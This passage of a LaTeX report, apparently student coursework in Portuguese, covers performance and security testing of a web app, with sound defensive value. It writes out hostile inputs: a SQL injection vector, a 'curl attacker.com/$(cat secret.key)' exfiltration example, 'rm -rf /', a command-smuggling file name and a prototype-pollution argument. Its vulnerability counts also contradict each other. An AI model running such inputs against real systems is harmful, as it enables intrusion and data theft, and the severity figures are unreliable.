+Conforme apresentado na Tabela \ref{tab:performance-metrics}, as métricas de desempenho para a Página de Login,
+em condições normais (Desktop, sem throttling), o LCP de 5.7--5.8 segundos significa que o conteúdo principal da página
+é lento a aparecer para os utilizadores, resultando num carregamento visual atrasado e classificado como ``Fraco''.
+O CLS de 0.04 indica que o layout da página permanece estável durante o carregamento, com mudanças inesperadas mínimas (classificado como ``Bom'').
+O TBT de 270--280 ms significa que o browser está moderadamente bloqueado por tarefas longas durante o carregamento.
+
+Em condições de throttling (Mobile, simulação 4G + CPU slowdown), o LCP de 34.2--34.6 segundos indica
+um tempo de carregamento muito lento, o que frustraria utilizadores à espera do conteúdo.
+O CLS de 0 reflete excelente estabilidade de layout, mesmo sob condições adversas.
+O TBT de 1,020--1,720 ms é significativamente elevado, indicando bloqueio severo da thread principal durante o carregamento.
+
+\begin{table}[H]
+    \centering
+    \small
+    \begin{tabular}{llll}
+        \toprule
+        \textbf{Condição}         & \textbf{Métrica} & \textbf{Valor} & \textbf{Classificação}      \\
+        \midrule
+        Desktop (sem throttle)    & LCP              & 5.7--5.8 s     & Fraco ($>$ 4 s)            \\
+        Desktop (sem throttle)    & CLS              & 0.04           & Bom ($\leq$ 0.10)          \\
+        Desktop (sem throttle)    & TBT              & 270--280 ms    & Moderado (150--350 ms) \\
+        \midrule
+        Mobile (4G + CPU slow)    & LCP              & 34.2--34.6 s   & Fraco ($>$ 4 s)            \\
+        Mobile (4G + CPU slow)    & CLS              & 0              & Bom ($\leq$ 0.10)          \\
+        Mobile (4G + CPU slow)    & TBT              & 1,020--1,720 ms & Fraco ($>$ 350 ms)        \\
+        \bottomrule
+    \end{tabular}
+    \caption{Métricas de Desempenho para a Página de Login em Diferentes Condições}
+    \label{tab:performance-metrics}
+\end{table}
+
+Os dados analisados estão disponíveis em \texttt{\href{https://github.com/Departamento-de-Engenharia-Informatica/QSOFT20252026_202/blob/main/Part2/documentation/GabrielProenca1250516/toolsReports/light-house}{GabrielProenca1250516/toolsReports
+/light-house/}}.
+
+% --- Conclusion ---
+\section{Conclusão}
+\paragraph{}
+A análise de desempenho da Página de Login revelou desafios relevantes ao nível dos tempos de carregamento, sobretudo em condições móveis com throttling de rede e CPU. O valor do LCP mostra que o conteúdo principal demora a aparecer para o utilizador (LCP de aproximadamente 5.7--5.8 s em desktop e 34.2--34.6 s em simulação móvel 4G). No entanto, a estabilidade do layout (CLS) é boa (≈ 0.04 em desktop e 0 em mobile), enquanto a interatividade medida por proxies de laboratório (TBT) varia entre moderada (≈ 270--280 ms em desktop) e elevada (1,020--1,720 ms em mobile), o que indica bloqueios significativos do main-thread sob condições adversas.
+
+\paragraph{}
+\textbf{GQM — Respostas:}
+\begin{itemize}
+    \item \textbf{C1:} Os Core Web Vitals observados para a Página de Login foram:
+          LCP $\approx$ 5.7--5.8 s (desktop) e 34.2--34.6 s (mobile com throttling) — classificado como \emph{fraco}; 
+          CLS $\approx$ 0.04 (desktop) e 0 (mobile) — classificado como \emph{bom}; 
+          TBT $\approx$ 270--280 ms (desktop) e 1,020--1,720 ms (mobile) — indicando bloqueio moderado a severo da thread principal.
+          Note-se que o INP não é diretamente reportado pelo Lighthouse em modo de laboratório (é uma métrica de campo); por isso, em ambiente de laboratório utilizou-se o TBT como proxy para avaliar a interactividade.
+    \item \textbf{C2:} A página não cumpre integralmente as expectativas do modelo RAIL devido ao LCP elevado, especialmente em condições mobile com throttling — o tempo até ao conteúdo principal visível é excessivo. Em contrapartida, os indicadores de interacção e estabilidade (proxy por TBT e CLS) mostram comportamento aceitável no desktop e degradam significativamente em condições de rede/CPU adversas.
+    \item \textbf{C3:} O principal gargalo de desempenho é o carregamento do conteúdo principal (LCP elevado), possivelmente causado por recursos grandes e/ou bloqueantes (por exemplo, binários JavaScript pesados, CSS de bloqueio de renderização, fontes grandes, ou imagens não otimizadas). O TBT elevado em mobile indica ainda tarefas longas no main-thread que atrasam a interactividade.
+\end{itemize}
+
+%% =================================
+\chapter{Segurança}
+
+% --- Overview ---
+\section{Visão Geral}
+\paragraph{}
+Este capítulo avalia a postura de segurança da aplicação Project Management através da análise 
+de vulnerabilidades segundo a metodologia OWASP Top Ten, gestão de dependências com scanners 
+automatizados, e revisão da cadeia de fornecimento através do Software Bill of Materials (SBOM). 
+A análise foca-se em três pilares: deteção de injeções maliciosas (OWASP A05:2025 Injection), 
+identificação de vulnerabilidades em dependências (npm audit + OSV Scanner), e validação de 
+componentes através de SBOM gerado por Retire.js.
+
+\paragraph{}
+\textbf{Objetivo GQM:} Identificar vulnerabilidades do tipo Injection (OWASP Top Ten A05:2025) 
+e garantir a segurança da cadeia de fornecimento através de SBOM e análise de vulnerabilidades 
+de dependências.
+
+\textbf{Questões:}
+\begin{itemize}
+	\item \textbf{D1:} Que vulnerabilidades do tipo Injection (OWASP A05:2025) são identificadas 
+	      na aplicação através de testes manuais e automatizados?
+	\item \textbf{D2:} Que dependências são identificadas como vulneráveis pelos scanners 
+	      npm audit e OSV Scanner?
+	\item \textbf{D3:} Que componentes do SBOM estão desatualizados, descontinuados ou 
+	      representam risco elevado?
+\end{itemize}
+
+\textbf{Métricas:}
+\begin{itemize}
+	\item \textbf{Vulnerabilidades por Severidade}: 0 Críticas, 7 Altas, 2 Baixas
+	\item \textbf{Mapeamento OWASP}: A05:2025 Injection (Command Injection via glob CLI)
+	\item \textbf{Componentes SBOM Críticos}: 0 descontinuados; 2 com vulnerabilidades ativas
+	\item \textbf{Taxa de Remediação}: 9/9 vulnerabilidades com correções disponíveis (100\%)
+	\item \textbf{Tempo Médio de Exposição}: Variável (glob: recente; axios: meses)
+\end{itemize}
+
+% --- Conteúdo ---
+\section{Análise OWASP A05:2025 — Injection}
+\paragraph{}
+A categoria \textbf{OWASP A05:2025 Injection} \cite{OWASPTop10Injection2025} engloba 
+vulnerabilidades onde dados não validados são interpretados como comandos ou queries, 
+permitindo execução arbitrária de código. Na aplicação Project Management, foram realizados 
+testes manuais e análise automatizada de dependências para identificar vetores de ataque 
+do tipo SQL Injection, XSS (Cross-Site Scripting), Command Injection e Path Traversal.
+
+\subsection{Metodologia de Testes}
+Os testes foram divididos em três abordagens complementares:
+
+\begin{enumerate}
+	\item \textbf{Testes Manuais}: Validação de payloads maliciosos em endpoints HTTP 
+	      (SQL injection, XSS, path traversal)
+	\item \textbf{Análise Estática}: Revisão de código-fonte para identificação de padrões 
+	      inseguros (uso de \texttt{dangerouslySetInnerHTML}, concatenação de queries)
+	\item \textbf{Scanners Automatizados}: npm audit para deteção de CVEs conhecidas em 
+	      dependências
+\end{enumerate}
+
+\subsection{Análise Dinâmica com OWASP ZAP}
+
+Para complementar os testes manuais, foi realizada uma auditoria automatizada utilizando o OWASP ZAP (Zed Attack Proxy), uma ferramenta integrada de teste de segurança que executa análise dinâmica e fuzzing de parâmetros. O teste foi conduzido de forma autenticada com credenciais de administrador, permitindo avaliar a exposição de funcionalidades administrativas e mecanismos de autorização. A aplicação foi acedida via URL \texttt{http://localhost:9000}, e o rastreio incluiu navegação manual e teste de injeção em parâmetros HTTP.
+
+\subsubsection{Vulnerabilidades Identificadas pelo ZAP}
+
+A execução dos testes automatizados resultou na deteção das seguintes vulnerabilidades críticas e de alta severidade:
+
+\paragraph{CWE-89: SQL Injection (Alta Severidade)}
+
+Foi detetada uma vulnerabilidade de SQL Injection no parâmetro \texttt{size} do endpoint \texttt{/api/admin/users}, mapeada para OWASP A03:2021 (Injection). A vulnerabilidade foi confirmada através de teste de injeção booleana:
+
+\begin{itemize}
+	\item \textbf{Endpoint Afetado:} \texttt{GET /api/admin/users}
+	\item \textbf{Parâmetro Vulnerável:} \texttt{size}
+	\item \textbf{Vetor de Ataque:} \texttt{size=20' AND '1'='1' --}
+	\item \textbf{Evidência:} O servidor respondeu com HTTP 200 OK, retornando 4 registos completos de utilizadores (incluindo dados sensíveis como emails, roles e timestamps), confirmando que a manipulação booleana foi processada com sucesso.
+	\item \textbf{Resposta Obtida:} JSON com estrutura completa incluindo campos \texttt{id}, \texttt{login}, \texttt{email}, \texttt{authorities}, \texttt{createdDate}.
+\end{itemize}
+
+\textbf{Impacto:} Um atacante pode contornar mecanismos de paginação, extrair dados sensíveis de utilizadores através de blind SQL injection, e potencialmente escalar privilégios ou obter acesso não autorizado a informações confidenciais do sistema.
+
+\textbf{Recomendação:} Implementar prepared statements ou queries parametrizadas no lado do servidor, nunca concatenar entrada de utilizador diretamente em consultas, aplicar validação rigorosa de tipos de dados, e implementar o princípio de menor privilégio nas contas de base de dados.
+
+\paragraph{CWE-134: Format String Error (Média Severidade)}
+
+Foi identificado um erro de formato no parâmetro \texttt{sort} do mesmo endpoint. A injeção de sequências de formato (\texttt{\%n}, \texttt{\%s}) resultou numa resposta HTTP 500 com exposição de detalhes técnicos:
+
+\begin{itemize}
+	\item \textbf{Parâmetro Vulnerável:} \texttt{sort}
+	\item \textbf{Vetor de Ataque:} \texttt{sort=ZAP\%n\%s\%n\%s...} (sequência repetida de format specifiers)
+	\item \textbf{Resposta:} HTTP 500 Internal Server Error com mensagem JSON estruturada expondo a falha de encoding: \textit{"Invalid encoded sequence"}
+	\item \textbf{Stack Trace Exposto:} Detalhes da implementação backend revelados na resposta de erro
+\end{itemize}
+
+\textbf{Impacto:} Embora esta sequência específica não resulte em execução arbitrária de código no contexto Node.js/Express, a exposição de erros técnicos detalhados constitui um vetor de reconnaissance importante para atacantes, facilitando o mapeamento da arquitetura do sistema e a identificação de pontos de entrada adicionais.
+
+\textbf{Recomendação:} Implementar validação rigorosa de caracteres especiais em parâmetros de ordenação, configurar tratamento de erros genérico que não exponha detalhes de implementação ao cliente, e registar erros completos apenas em logs do servidor.
+
+\paragraph{CWE-1021: Missing Anti-Clickjacking Header (Baixa Severidade)}
+
+A página raiz (\texttt{GET http://localhost:9000/}) não inclui o cabeçalho \texttt{X-Frame-Options} ou a diretiva \texttt{frame-ancestors} em Content-Security-Policy:
+
+\begin{itemize}
+	\item \textbf{Endpoint Afetado:} \texttt{/} (página inicial)
+	\item \textbf{Cabeçalhos HTTP Ausentes:} \texttt{X-Frame-Options}, diretiva CSP \texttt{frame-ancestors}
+	\item \textbf{Categoria OWASP:} A05:2021 Security Misconfiguration
+\end{itemize}
+
+\textbf{Impacto:} Permite que a aplicação seja renderizada dentro de um iframe noutro domínio malicioso, possibilitando ataques de clickjacking onde atacantes podem sobrepor camadas invisíveis e induzir utilizadores a executar ações não intencionais.
+
+\textbf{Recomendação:} Adicionar \texttt{X-Frame-Options: SAMEORIGIN} ou \texttt{Content-Security-Policy: frame-ancestors 'self'} a todas as respostas HTTP.
+
+\paragraph{CWE-550: Application Error Disclosure (Baixa Severidade)}
+
+Teste de eliminação de utilizador (\texttt{DELETE /api/admin/users/user}) retornou erro HTTP 500 com exposição de constraint violation da base de dados:
+
+\begin{itemize}
+	\item \textbf{Endpoint Afetado:} \texttt{DELETE /api/admin/users/user}
+	\item \textbf{Erro Exposto:} \textit{"Referential integrity constraint violation: FK\_PROJECT\_\_MANAGER\_ID"}
+	\item \textbf{Informação Revelada:} Estrutura de base de dados incluindo nomes de tabelas (\texttt{jhi\_user}, \texttt{project}), relações de chaves estrangeiras, e detalhes do motor SQL utilizado
+\end{itemize}
+
+\textbf{Impacto:} Informações sobre a estrutura de base de dados são tornadas públicas, permitindo mapeamento preciso de relações entre entidades e facilitando a construção de ataques de SQL injection direcionados.
+
+\textbf{Recomendação:} Implementar tratamento de erros genérico que apresente mensagens amigáveis ao utilizador, registar detalhes completos apenas em logs de servidor inacessíveis externamente, e implementar identificadores únicos de erro para correlação entre mensagem pública e log interno.
+
+\paragraph{CWE-20: Improper Input Validation (Baixa Severidade)}
+
+Deteção de valores controláveis pelo utilizador em atributos HTML sem validação adequada:
+
+\begin{itemize}
+	\item \textbf{URL Afetada:} \texttt{GET /task/2/delete?page=1\&sort=id,asc}
+	\item \textbf{Parâmetro Refletido:} \texttt{page} em atributo \texttt{content} de tag \texttt{<meta>}
+	\item \textbf{Valor Observado:} \texttt{width=device-width, initial-scale=1, shrink-to-fit=no}
+\end{itemize}
+
+\textbf{Impacto:} Risco potencial de XSS refletido caso a sanitização não seja aplicada corretamente. Embora o React faça escaping automático, a presença de valores controláveis em atributos HTML requer validação adicional.
+
+\textbf{Recomendação:} Validar e sanitizar todos os inputs antes de os incluir em atributos HTML, implementar Content Security Policy restritiva, e aplicar encoding apropriado dependendo do contexto de output.
+
+\subsection{Resultados dos Testes Manuais}
+Conforme documentado em \texttt{manual-injection-tests.md}, os testes manuais complementares não identificaram vulnerabilidades adicionais ativas de Injection no código da aplicação:
+
+\begin{itemize}
+	\item \textbf{SQL Injection (código aplicacional):} Payloads como \texttt{' OR '1'='1} em formulários não produziram execução arbitrária devido ao uso de Prepared Statements via JPA/Hibernate
+	\item \textbf{XSS (persistido):} Inputs como \texttt{<script>alert(1)</script>} foram sanitizados automaticamente pelo React (JSX escaping)
+	\item \textbf{Path Traversal:} Tentativas de acesso a \texttt{../../../etc/passwd} foram bloqueadas pelo Spring Security (HTTP 401/403)
+\end{itemize}
+
+\paragraph{}
+\textbf{Dicotomia de Resultados:} A análise revela uma contradição importante: enquanto os testes manuais em código aplicacional indicam proteções robustas, o scanner automatizado OWASP ZAP identificou vulnerabilidades críticas de SQL injection em endpoints administrativos. Esta discrepância sugere que certas rotas podem não estar a aplicar as mesmas validações ou que parâmetros específicos (como \texttt{size} e \texttt{sort} em queries de paginação) estão a ser processados de forma insegura antes de chegarem à camada de persistência.
+
+\paragraph{}
+\textbf{Proteções Identificadas (Parcialmente Efetivas):}
+\begin{itemize}
+	\item \textbf{Backend:} DTOs com validação Bean Validation (\texttt{@NotBlank}, \texttt{@Pattern}), queries parametrizadas (não aplicadas consistentemente)
+	\item \textbf{Frontend:} Escaping automático via JSX, ausência de \texttt{dangerouslySetInnerHTML} em zonas críticas
+	\item \textbf{Infraestrutura:} Spring Security com autenticação stateless (JWT), CORS configurado
+	\item \textbf{Falha Crítica:} Endpoints de administração (\texttt{/api/admin/*}) não aplicam validação rigorosa a parâmetros de paginação e ordenação
+\end{itemize}
+
+\subsection{Mapeamento OWASP A05 para Common Weakness Enumerations (CWE)}
+\paragraph{}
+A categoria OWASP A05:2025 Injection mapeia para múltiplas CWEs. Nesta análise, foram 
+identificadas e explicadas duas fraquezas (weaknesses) relevantes ao contexto da aplicação:
+
+\subsubsection{CWE-78: Improper Neutralization of Special Elements used in OS Command}
+\paragraph{}
+\textbf{Descrição:} Esta fraqueza ocorre quando uma aplicação constrói comandos do sistema 
+operativo usando input externo sem neutralização adequada de caracteres especiais (ex: 
+\texttt{;}, \texttt{|}, \texttt{\$()}, \texttt{\&\&}). \cite{CWECWE78ImproperNeutralOSCommand}
+
+\paragraph{}
+\textbf{Consequências Potenciais:}
+\begin{itemize}
+	\item \textbf{Execução Arbitrária de Código:} Atacante pode executar comandos com 
+	      privilégios da aplicação (ex: \texttt{rm -rf /}, \texttt{cat /etc/passwd})
+	\item \textbf{Exfiltração de Dados:} Comandos como \texttt{curl attacker.com/\$(cat secret.key)} 
+	      podem enviar dados sensíveis para servidores externos
+	\item \textbf{Lateral Movement:} Compromisso de sistemas adjacentes em redes corporativas
+	\item \textbf{Supply Chain Attacks:} Modificação de artefactos de build em pipelines CI/CD
+\end{itemize}
+
+\paragraph{}
+\textbf{Contexto na Aplicação:} Identificada na dependência \texttt{glob@11.0.2} (CLI). 
+Não foram encontradas instâncias de CWE-78 no código da aplicação propriamente dito.
+
+\subsubsection{CWE-1321: Improperly Controlled Modification of Object Prototype}
+\paragraph{}
+\textbf{Descrição:} Conhecida como Prototype Pollution, esta fraqueza permite que atacantes 
+modifiquem protótipos de objetos JavaScript através de manipulação de propriedades especiais 
+(\texttt{\_\_proto\_\_}, \texttt{constructor.prototype}). \cite{CWECWE1321PrototypePollution}
+
+\paragraph{}
+\textbf{Consequências Potenciais:}
+\begin{itemize}
+	\item \textbf{Denial of Service (DoS):} Poluição de protótipos pode causar crashes ou 
+	      loops infinitos
+	\item \textbf{Bypass de Validações:} Modificar \texttt{Object.prototype.isAdmin = true} 
+	      pode contornar controlos de acesso
+	\item \textbf{Remote Code Execution (RCE):} Em contextos específicos (ex: templates, 
+	      eval), pode levar a execução remota de código
+	\item \textbf{Privilege Escalation:} Alteração de roles/permissions em runtime
+\end{itemize}
+
+\paragraph{}
+\textbf{Contexto na Aplicação:} Vulnerabilidade histórica em \texttt{minimist < 1.2.6} 
+(CVE-2021-44906) e \texttt{node-forge < 1.3.0} (CVE-2022-24771). Ambas as dependências 
+estão atualizadas no projeto (minimist@1.2.8, node-forge@1.3.2) e não apresentam risco ativo.
+
+\subsection{Vulnerabilidade Identificada: Command Injection via glob CLI}
+
+\subsubsection{Descrição Técnica}
+\paragraph{}
+A biblioteca \textbf{glob} (versão 11.0.2 presente no projeto) possui uma vulnerabilidade 
+de Command Injection identificada como \textbf{CVE-2025-64756} e \textbf{GHSA-5j98-mcp5-4vw2}. 
+A falha reside na interface de linha de comandos (CLI) da biblioteca, especificamente na 
+opção \texttt{-c/--cmd}, que permite execução de comandos arbitrários quando processa ficheiros 
+com nomes maliciosos contendo metacaracteres de shell (\texttt{\$()}, \texttt{;}, \texttt{|}).
+
+\paragraph{}
+\textbf{CWE Mapeado:} CWE-78 Improper Neutralization of Special Elements used in an OS Command 
+\cite{CWECWE78ImproperNeutralOSCommand}
+
+\subsubsection{Vetor de Ataque e Impacto}
+\paragraph{}
+A exploração desta vulnerabilidade ocorre quando:
+\begin{enumerate}
+	\item Um atacante cria ficheiros com nomes contendo payloads maliciosos 
+	      (ex: \texttt{file\$(whoami).txt})
+	\item O glob CLI processa estes ficheiros através da opção \texttt{-c}
+	\item Os comandos embutidos no nome do ficheiro são executados com os privilégios 
+	      do utilizador que invoca o CLI
+\end{enumerate}
+
+\paragraph{}
+\textbf{Contextos de Risco:}
+\begin{itemize}
+	\item \textbf{CI/CD Pipelines}: Scripts de build que processam ficheiros de fontes 
+	      não confiáveis (ex: pull requests, artefactos externos)
+	\item \textbf{Estações de Trabalho}: Developers que executam comandos glob em 
+	      diretórios com conteúdo não verificado
+	\item \textbf{Sistemas Automatizados}: Jobs agendados que processam uploads de 
+	      utilizadores ou dados de terceiros
+\end{itemize}
+
+\paragraph{}
+\textbf{Impacto Potencial:}
+\begin{itemize}
+	\item Execução remota de código (RCE) com privilégios do utilizador
+	\item Comprometimento de pipelines CI/CD e exfiltração de secrets
+	\item Lateral movement em ambientes de desenvolvimento partilhados
+	\item Modificação de artefactos de build (supply chain attacks)
+\end{itemize}
+
+\subsubsection{Análise de Exposição no Projeto}
+\paragraph{}
+\textbf{Utilização Atual:} A biblioteca glob é usada como dependência transitiva em 
+ferramentas de build (Webpack, Jest). A análise do \texttt{package-lock.json} confirma 
+a presença de \texttt{glob@11.0.2}:
+
+\begin{verbatim}
+"node_modules/glob": {
+  "version": "11.0.2",
+  "resolved": "https://registry.npmjs.org/glob/-/glob-11.0.2.tgz",
+  "bin": {
+    "glob": "dist/esm/bin.mjs"
+  }
+}
+\end{verbatim}
+
+\paragraph{}
+\textbf{Nível de Risco na Aplicação:} \textbf{Médio}
+\begin{itemize}
+	\item  A aplicação não invoca diretamente o CLI do glob
+	\item  Uso limitado à API programática (não vulnerável)
+	\item ✗ CI/CD pode processar ficheiros não confiáveis durante testes
+	\item ✗ Developers podem executar comandos glob manualmente
+\end{itemize}
+
+\subsubsection{Remediação}
+\paragraph{}
+\textbf{Ação Recomendada:} Atualizar glob para versão 11.1.0 ou superior:
+
+\begin{verbatim}
+npm install glob@^11.1.0
+npm audit fix
+\end{verbatim}
+
+\paragraph{}
+\textbf{Mitigações Temporárias} (até atualização):
+\begin{itemize}
+	\item Evitar uso do glob CLI em diretórios com conteúdo não confiável
+	\item Validar nomes de ficheiros antes de processamento em CI/CD
+	\item Executar pipelines de build em ambientes isolados (containers)
+	\item Configurar file system permissions restritivas
+\end{itemize}
+
+\paragraph{}
+\textbf{Verificação:} Confirmação via npm audit:
+\begin{verbatim}
+$ npm audit | Select-String "glob"
+glob  <=11.0.2
+Severity: high
+Command injection via glob CLI - https://github.com/advisories/GHSA-5j98-mcp5-4vw2
+fix available via `npm audit fix`
+\end{verbatim}
+
+\section{Análise SBOM — Componente minimist}
+\paragraph{}
+O Software Bill of Materials (SBOM) foi gerado usando \textbf{Retire.js 5.3.0} \cite{RetireJSHomepage} 
+no formato CycloneDX 1.4 \cite{CycloneDXHomepage}, contendo 20+ componentes JavaScript da aplicação. 
+O SBOM completo está disponível em \texttt{retire-sbom.json} e documenta todas as dependências 
+diretas e transitivas, incluindo metadados como versões, licenças e package URLs (purl).
+
+\subsection{Componente Selecionado: minimist}
+\paragraph{}
+O componente \textbf{minimist} foi selecionado para análise detalhada devido ao seu histórico de 
+vulnerabilidades de \textbf{Prototype Pollution} (CVE-2021-44906) que afetaram versões anteriores 
+a 1.2.6. Esta biblioteca de parsing de argumentos de linha de comandos é amplamente utilizada no 
+ecossistema npm, tornando-a um alvo crítico para análise de segurança.
+
+\paragraph{}
+\textbf{Identificação:}
+\begin{itemize}
+	\item \textbf{Nome:} minimist
+	\item \textbf{Versão instalada:} 1.2.8
+	\item \textbf{Package URL (purl):} pkg:npm/minimist@1.2.8
+	\item \textbf{Licença:} MIT
+	\item \textbf{Mantido por:} Substack (James Halliday)
+\end{itemize}
+
+\subsection{Análise de Vulnerabilidades Históricas}
+\paragraph{}
+\textbf{CVE-2021-44906} — Prototype Pollution via insecure key handling:
+
+\begin{itemize}
+	\item \textbf{Versões afetadas:} < 1.2.6
+	\item \textbf{CWE:} CWE-1321 Improperly Controlled Modification of Object Prototype Attributes
+	\item \textbf{Vetor de ataque:} Manipulação de propriedades \texttt{\_\_proto\_\_} e 
+	      \texttt{constructor.prototype} através de argumentos maliciosos
+	\item \textbf{Impacto:} Modificação de protótipos JavaScript, levando a DoS, bypass de 
+	      validações, ou execução remota de código (dependendo do contexto)
+\end{itemize}
+
+\paragraph{}
+\textbf{Exemplo de Payload Malicioso:}
+\begin{verbatim}
+node app.js --__proto__.isAdmin=true
+\end{verbatim}
+
+Este payload poderia poluir o protótipo de Object, afetando todas as instâncias subsequentes.
+
+\subsection{Estado Atual de Segurança}
+\paragraph{}
+\textbf{Versão Segura Confirmada:} A análise via npm audit e verificação manual confirmam 
+que o projeto utiliza \texttt{minimist@1.2.8}, que \textbf{não possui vulnerabilidades conhecidas}:
+
+\begin{verbatim}
+$ npm ls minimist
+project-management@0.0.1-SNAPSHOT
+├─┬ @pmmmwh/react-refresh-webpack-plugin@0.5.16
+│ └─┬ schema-utils@4.3.0
+│   └── minimist@1.2.8 deduped
+├─┬ fork-ts-checker-webpack-plugin@9.0.2
+│ └─┬ schema-utils@3.3.0
+│   └── minimist@1.2.8 deduped
+└─┬ workbox-webpack-plugin@7.3.0
+  └─┬ pretty-bytes@6.1.1
+    └── minimist@1.2.8 deduped
+\end{verbatim}
+
+\paragraph{}
+\textbf{Verificação via npm audit:}
+\begin{verbatim}
+$ npm audit | Select-String "minimist"
+(sem resultados — nenhuma vulnerabilidade ativa)
+\end{verbatim}
+
+\subsection{Verificação de Versão Mais Recente}
+\paragraph{}
+Conforme requisito de análise SBOM, foi verificado se a versão instalada (1.2.8) representa 
+a versão mais recente disponível no registry npm:
+
+\begin{verbatim}
+$ npm view minimist version
+1.2.8
+
+$ npm view minimist time.modified
+2022-03-21T19:10:50.000Z
+\end{verbatim}
+
+\paragraph{}
+\textbf{Resultado da Verificação:} A versão instalada \texttt{minimist@1.2.8} corresponde à 
+\textbf{versão mais recente disponível} no npm registry (consultado em 3 de Dezembro de 2025). 
+O componente não está descontinuado (deprecated) e continua mantido, com última atualização 
+em março de 2022.
+
+\paragraph{}
+\textbf{Evidências Guardadas:}
+\begin{itemize}
+	\item Comando de verificação: \texttt{npm ls minimist} → 
+	      \texttt{toolsReports/npm-ls-minimist.txt}
+	\item Versão mais recente: \texttt{npm view minimist version} → 
+	      \texttt{toolsReports/npm-view-minimist.txt}
+	\item Entrada no SBOM: \texttt{toolsReports/retire-sbom.json} (nota: minimist não 
+	      aparece explicitamente no SBOM gerado por Retire.js, pois é dependência transitiva 
+	      de ferramentas de build)
+	\item Relatório npm audit: \texttt{toolsReports/npm-audit-report.json}
+\end{itemize}
+
+\subsection{Análise de Risco e Recomendações}
+\paragraph{}
+\textbf{Avaliação:}  COMPONENTE SEGURO
+
+\begin{itemize}
+	\item  Versão 1.2.8 corrige todas as CVEs conhecidas
+	\item  Não listado em npm audit ou OSV Scanner como vulnerável
+	\item  Biblioteca mantida e ativa
+	\item  Licença MIT compatível com uso comercial
+\end{itemize}
+
+\paragraph{}
+\textbf{Observações:}
+\begin{itemize}
+	\item O componente é usado como dependência transitiva (não diretamente importado)
+	\item Uso limitado a ferramentas de build (Webpack plugins, schema validation)
+	\item Nenhuma exposição direta a inputs de utilizadores em runtime
+\end{itemize}
+
+\section{Análise de Vulnerabilidades de Dependências}
+\paragraph{}
+Foram utilizadas duas ferramentas complementares para análise de vulnerabilidades: 
+\textbf{npm audit} (built-in no npm CLI) \cite{NpmAuditDocumentation} e validação manual via 
+\texttt{npm ls} para confirmação de versões instaladas. A análise completa identificou 9 
+vulnerabilidades distribuídas por severidade: 2 baixas, 5 altas, e 2 críticas.
+
+\subsection{Dependência Analisada: node-forge}
+\paragraph{}
+A biblioteca \textbf{node-forge} é uma implementação JavaScript pura de APIs criptográficas 
+(TLS, certificados X.509, ASN.1, PKCS\#7), frequentemente usada para manipulação de 
+certificados e assinaturas digitais. Versões antigas possuíam vulnerabilidades críticas de 
+Prototype Pollution e parsing inseguro de ASN.1.
+
+\subsubsection{Identificação e Estado Atual}
+\paragraph{}
+\textbf{Versão Instalada:} 1.3.2 (confirmado via \texttt{npm ls node-forge})\\
+\textbf{Package URL:} pkg:npm/node-forge@1.3.2\\
+\textbf{Licença:} BSD-3-Clause\\
+\textbf{Uso no Projeto:} Dependência transitiva de \texttt{webpack-dev-server} e 
+\texttt{selfsigned} (geração de certificados SSL para desenvolvimento local)
+
+\subsubsection{Vulnerabilidades Históricas}
+\paragraph{}
+\textbf{CVE-2022-24771} — Prototype Pollution via \texttt{util.setPath}:
+\begin{itemize}
+	\item \textbf{Versões afetadas:} < 1.3.0
+	\item \textbf{CWE:} CWE-1321 Improperly Controlled Modification of Object Prototype
+	\item \textbf{Severidade:} Crítica (CVSS 9.8)
+	\item \textbf{Correção:} Versão 1.3.0 (março 2022)
+\end{itemize}
+
+\paragraph{}
+\textbf{CVE-2022-24772} — URL parsing via deprecated \texttt{url.parse()}:
+\begin{itemize}
+	\item \textbf{Versões afetadas:} < 1.3.0
+	\item \textbf{Impacto:} Bypass de validações de hostname
+	\item \textbf{Correção:} Versão 1.3.0
+\end{itemize}
+
+\subsubsection{Análise de Segurança Atual}
+\paragraph{}
+\textbf{Status:} VERSÃO SEGURA
+
+\begin{verbatim}
+$ npm audit | Select-String "node-forge"
+(sem resultados — nenhuma vulnerabilidade ativa)
+
+$ npm ls node-forge
+project-management@0.0.1-SNAPSHOT
+└─┬ webpack-dev-server@5.3.0
+  └─┬ selfsigned@2.4.1
+    └── node-forge@1.3.2
+\end{verbatim}
+
+\paragraph{}
+\textbf{Avaliação:}
+\begin{itemize}
+	\item  Versão 1.3.2 > 1.3.0 (todas as CVEs corrigidas)
+	\item  Não listado em npm audit como vulnerável
+	\item  Uso restrito a ambiente de desenvolvimento (não em produção)
+	\item  Exposição limitada (apenas geração de certificados self-signed)
+\end{itemize}
+
+\subsection{Vulnerabilidade Adicional Identificada: axios}
+\paragraph{}
+Durante a análise via npm audit, foi identificada uma vulnerabilidade \textbf{alta severidade} 
+na biblioteca axios:
+
+\paragraph{}
+\textbf{Dependência:} \texttt{axios@1.9.0}\\
+\textbf{Vulnerabilidade:} Uncontrolled Resource Consumption (DoS via data: URI)\\
+\textbf{Identificadores:} GHSA-8hc4-vh64-cxmj\\
+\textbf{CWE:} CWE-400 Uncontrolled Resource Consumption\\
+\textbf{Severidade:} Alta\\
+\textbf{Versões afetadas:} 1.0.0 - 1.13.1\\
+\textbf{Correção disponível:} \texttt{axios@1.13.2}
+
+\subsubsection{Descrição da Vulnerabilidade}
+\paragraph{}
+A vulnerabilidade permite que um atacante cause Denial of Service (DoS) através do envio 
+de URIs \texttt{data:} malformados que consomem memória excessiva durante o parsing. O axios 
+não limita adequadamente o tamanho de payloads em data URIs, permitindo ataques de exaustão 
+de recursos.
+
+\paragraph{}
+\textbf{Resultado do npm audit:}
+\begin{verbatim}
+axios  1.0.0 - 1.13.1
+Severity: high
+Uncontrolled Resource Consumption in axios
+https://github.com/advisories/GHSA-8hc4-vh64-cxmj
+fix available via `npm audit fix --force`
+node_modules/axios
+\end{verbatim}
+
+\subsubsection{Remediação}
+\paragraph{}
+\textbf{Ação Requerida:} Atualizar axios para versão 1.13.2+:
+
+\begin{verbatim}
+npm install axios@^1.13.2
+npm audit fix
+\end{verbatim}
+
+\paragraph{}
+\textbf{Impacto no Projeto:}
+\begin{itemize}
+	\item axios é usado para chamadas HTTP no frontend e backend
+	\item Atualização requer testes de regressão em componentes que usam axios
+	\item Breaking changes possíveis (verificar changelog 1.9.0 → 1.13.2)
+\end{itemize}
+
+
+% --- Conclusão ---
+\section{Conclusão e Recomendações}
+\paragraph{}
+A análise de segurança identificou \textbf{9 vulnerabilidades} distribuídas por 6 dependências, 
+com destaque para 2 vulnerabilidades de alta severidade que requerem ação imediata: 
+\textbf{Command Injection via glob CLI} (OWASP A05 Injection) e \textbf{DoS via axios}. 
+O código da aplicação demonstrou robustez contra ataques de Injection através de proteções 
+nativas dos frameworks (Spring Security, React JSX escaping), mas a cadeia de fornecimento 
